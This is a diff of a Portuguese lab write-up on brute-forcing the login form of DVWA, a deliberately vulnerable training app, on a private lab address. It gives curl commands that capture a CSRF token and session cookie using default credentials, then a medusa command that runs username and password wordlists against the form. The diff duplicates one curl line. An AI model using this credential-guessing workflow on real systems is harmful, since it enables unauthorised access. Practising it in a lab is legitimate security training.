@@ -107,10 +107,14 @@ Durante os testes iniciais na aplicação web, foram identificados dois comporta
 Para eliminar os falsos positivos e auditar corretamente o endpoint de Brute Force do DVWA (`/dvwa/vulnerabilities/brute/index.php`), o fluxo foi estruturado em duas etapas:
 
 1. **Captura automatizada do `PHPSESSID` via `curl`:**
-   * `curl -s -c cookies.txt "[http://192.168.56.101/dvwa/login.php](http://192.168.56.101/dvwa/login.php)" > /dev/null`
-   * `TOKEN=$(curl -s -b cookies.txt "[http://192.168.56.101/dvwa/login.php](http://192.168.56.101/dvwa/login.php)" | grep -oP "user_token' value='\K[^']+")`
+   * `curl -s -c cookies.txt "http://192.168.56.101/dvwa/login.php" > /dev/null`
+   * `TOKEN=$(curl -s -b cookies.txt "http://192.168.56.101/dvwa/login.php" | grep -oP "user_token' value='\K[^']+")
+curl -s -L -b cookies.txt -c cookies.txt -d "username=admin&password=password&Login=Login&user_token=$TOKEN" "http://192.168.56.101/dvwa/login.php" > /dev/null`
    * `curl -s -L -b cookies.txt -c cookies.txt -d "username=admin&password=password&Login=Login&user_token=$TOKEN" "http://192.168.56.101/dvwa/login.php" > /dev/null`
    * `PHPSESSID=$(grep PHPSESSID cookies.txt | awk '{print $7}')`
+   * `echo "Seu PHPSESSID válido é: $PHPSESSID"`
+   * `curl -I -b "PHPSESSID=$PHPSESSID; security=low" "http://192.168.56.101/dvwa/vulnerabilities/brute/index.php" | head -n 1`
+
 2. **Validação `HTTP 200 OK` e execução precisa com `-M web-form`:**
    * `medusa -h 192.168.56.101 -U users.txt -P pass.txt -M web-form -m FORM:"dvwa/vulnerabilities/brute/index.php" -m FORM-DATA:"get?username=&password=&Login=Login" -m DENY-SIGNAL:"Username and/or password incorrect." -m CUSTOM-HEADER:"Cookie: PHPSESSID=$PHPSESSID; security=low" -t 6`
 
